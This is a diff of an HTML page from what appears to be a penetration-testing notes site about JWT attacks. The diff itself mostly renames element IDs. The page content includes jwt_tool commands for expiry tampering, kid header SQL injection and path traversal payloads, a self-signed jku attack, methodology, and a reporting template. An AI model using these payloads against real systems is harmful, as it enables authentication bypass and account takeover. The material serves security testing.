+copyBtnbtn_037ea0b5e9d04e239feaf309c99a72f1.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Resubmit captured token after expiry\n# Or tamper exp to a past Unix timestamp\npython3 jwt_tool.py <token> -T   # modify exp field\n\n# If server accepts it — expiry not enforced\n`);copyBtnbtn_037ea0b5e9d04e239feaf309c99a72f1.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_037ea0b5e9d04e239feaf309c99a72f1.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Resubmit captured token after expiry
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Resubmit captured token after expiry
 </span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Or tamper exp to a past Unix timestamp
 </span>python3 jwt_tool.py &lt;token&gt; -T   <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">modify exp field
 </span>
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">If server accepts it &#8212; expiry not enforced</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org358c737" class="outline-3">
-<h3 id="org358c737">Attack 6: Header Parameter Injection</h3>
-<div class="outline-text-3" id="text-org358c737">
+<div id="outline-container-orgfd2cc93" class="outline-3">
+<h3 id="orgfd2cc93">Attack 6: Header Parameter Injection</h3>
+<div class="outline-text-3" id="text-orgfd2cc93">
 <p>
 <b>Severity:</b> High to Critical
 </p>
@@ -1267,19 +1267,19 @@ Optional header parameters tell the server where to find the
 verification key. These are attacker-controlled.
 </p>
 </div>
-<div id="outline-container-org4ee6535" class="outline-4">
-<h4 id="org4ee6535"><code>kid</code> (Key ID) Injection</h4>
-<div class="outline-text-4" id="text-org4ee6535">
+<div id="outline-container-orga323db1" class="outline-4">
+<h4 id="orga323db1"><code>kid</code> (Key ID) Injection</h4>
+<div class="outline-text-4" id="text-orga323db1">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_e17ac58203964e0ab38a990d5550ee90>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_01f7747488ac4f5685178e40cce95f7e>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_e17ac58203964e0ab38a990d5550ee90=document.querySelector('button[name=btn_e17ac58203964e0ab38a990d5550ee90]');
-copyBtnbtn_e17ac58203964e0ab38a990d5550ee90.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# SQL injection via kid\n# Set kid to: ' UNION SELECT 'attacker_secret' --\n# Server queries DB with unsanitised kid → returns known value\n# Sign token with that known value\n\n# Path traversal via kid\n# Set kid to: ../../dev/null\n# Server reads /dev/null as key (empty) → sign with empty string\npython3 jwt_tool.py <token> -T   # set kid to traversal payload\n# Then sign with empty secret\npython3 jwt_tool.py <token> -S hs256 -p \"\"\n`);copyBtnbtn_e17ac58203964e0ab38a990d5550ee90.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_e17ac58203964e0ab38a990d5550ee90.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_01f7747488ac4f5685178e40cce95f7e=document.querySelector('button[name=btn_01f7747488ac4f5685178e40cce95f7e]');
+copyBtnbtn_01f7747488ac4f5685178e40cce95f7e.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# SQL injection via kid\n# Set kid to: ' UNION SELECT 'attacker_secret' --\n# Server queries DB with unsanitised kid → returns known value\n# Sign token with that known value\n\n# Path traversal via kid\n# Set kid to: ../../dev/null\n# Server reads /dev/null as key (empty) → sign with empty string\npython3 jwt_tool.py <token> -T   # set kid to traversal payload\n# Then sign with empty secret\npython3 jwt_tool.py <token> -S hs256 -p \"\"\n`);copyBtnbtn_01f7747488ac4f5685178e40cce95f7e.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_01f7747488ac4f5685178e40cce95f7e.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">SQL injection via kid
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">SQL injection via kid
 </span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Set kid to: ' UNION SELECT 'attacker_secret' --
 </span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Server queries DB with unsanitised kid &#8594; returns known value
 </span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Sign token with that known value
@@ -1290,38 +1290,38 @@ let res = copyTextToClipboard(`# SQL injection via kid\n# Set kid to: ' UNION SE
 </span>python3 jwt_tool.py &lt;token&gt; -T   <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">set kid to traversal payload
 </span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Then sign with empty secret
 </span>python3 jwt_tool.py &lt;token&gt; -S hs256 -p <span style="color: var(--clr-string); background-color: var(--bg-string);">""</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgb9f0ff9" class="outline-4">
-<h4 id="orgb9f0ff9"><code>jku</code> / <code>x5u</code> (Remote Key URL)</h4>
-<div class="outline-text-4" id="text-orgb9f0ff9">
+<div id="outline-container-orgcdbde8f" class="outline-4">
+<h4 id="orgcdbde8f"><code>jku</code> / <code>x5u</code> (Remote Key URL)</h4>
+<div class="outline-text-4" id="text-orgcdbde8f">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_9bd6d5c96aaf484087766389c599daa0>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_07e3d66032244a3ba0af7afd777ea953>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_9bd6d5c96aaf484087766389c599daa0=document.querySelector('button[name=btn_9bd6d5c96aaf484087766389c599daa0]');
-copyBtnbtn_9bd6d5c96aaf484087766389c599daa0.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# 1. Host malicious JWKS on attacker server\n# 2. Set jku in JWT header to attacker URL\n# 3. Sign token with attacker's private key\n# 4. Server fetches attacker's public key and verifies as valid\n\n# jwt_tool\npython3 jwt_tool.py <token> -X s   # self-signed JKU attack\n`);copyBtnbtn_9bd6d5c96aaf484087766389c599daa0.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_9bd6d5c96aaf484087766389c599daa0.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_07e3d66032244a3ba0af7afd777ea953=document.querySelector('button[name=btn_07e3d66032244a3ba0af7afd777ea953]');
+copyBtnbtn_07e3d66032244a3ba0af7afd777ea953.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# 1. Host malicious JWKS on attacker server\n# 2. Set jku in JWT header to attacker URL\n# 3. Sign token with attacker's private key\n# 4. Server fetches attacker's public key and verifies as valid\n\n# jwt_tool\npython3 jwt_tool.py <token> -X s   # self-signed JKU attack\n`);copyBtnbtn_07e3d66032244a3ba0af7afd777ea953.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_07e3d66032244a3ba0af7afd777ea953.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">1. Host malicious JWKS on attacker server
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">1. Host malicious JWKS on attacker server
 </span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">2. Set jku in JWT header to attacker URL
 </span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">3. Sign token with attacker's private key
 </span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">4. Server fetches attacker's public key and verifies as valid
 </span>
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">jwt_tool
 </span>python3 jwt_tool.py &lt;token&gt; -X s   <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">self-signed JKU attack</span>
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
 </div>
 </div>
-<div id="outline-container-org041a007" class="outline-2">
-<h2 id="org041a007">Testing Methodology</h2>
-<div class="outline-text-2" id="text-org041a007">
+<div id="outline-container-org3761f58" class="outline-2">
+<h2 id="org3761f58">Testing Methodology</h2>
+<div class="outline-text-2" id="text-org3761f58">
 <ol class="org-ol">
 <li>Identify JWT — check <code>Authorization: Bearer</code> headers, cookies,
 and response bodies in Burp Suite</li>
@@ -1337,9 +1337,9 @@ and response bodies in Burp Suite</li>
 </ol>
 </div>
 </div>
-<div id="outline-container-orgddacdc8" class="outline-2">
-<h2 id="orgddacdc8">Reporting Template</h2>
-<div class="outline-text-2" id="text-orgddacdc8">
+<div id="outline-container-org23ccb66" class="outline-2">
+<h2 id="org23ccb66">Reporting Template</h2>
+<div class="outline-text-2" id="text-org23ccb66">
 <p>
 <b>Classification:</b> Insecure Authentication Mechanism
 <b>CVSS (algorithm none / no verification):</b> AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N = 9.1 Critical
@@ -1369,9 +1369,9 @@ unsanitised to a database query or file path</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-org423dce1" class="outline-2">
-<h2 id="org423dce1">Tools</h2>
-<div class="outline-text-2" id="text-org423dce1">
+<div id="outline-container-org81882d0" class="outline-2">
+<h2 id="org81882d0">Tools</h2>
+<div class="outline-text-2" id="text-org81882d0">
 <ul class="org-ul">
 <li><b>jwt.io</b> — browser decoder/encoder; rapid token inspection</li>
 <li><b>jwt<sub>tool</sub></b> — dedicated JWT attack tool; automates all attack classes</li>
@@ -1381,10 +1381,10 @@ unsanitised to a database query or file path</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-org8006599" class="outline-2">
-<h2 id="org8006599">Attack Decision Tree</h2>
-<div class="outline-text-2" id="text-org8006599">
-<pre class="example" id="org3f89f27">
+<div id="outline-container-org7f5db54" class="outline-2">
+<h2 id="org7f5db54">Attack Decision Tree</h2>
+<div class="outline-text-2" id="text-org7f5db54">
+<pre class="example" id="org1587a1a">
 JWT found in request
 │
 ├─ alg: none?
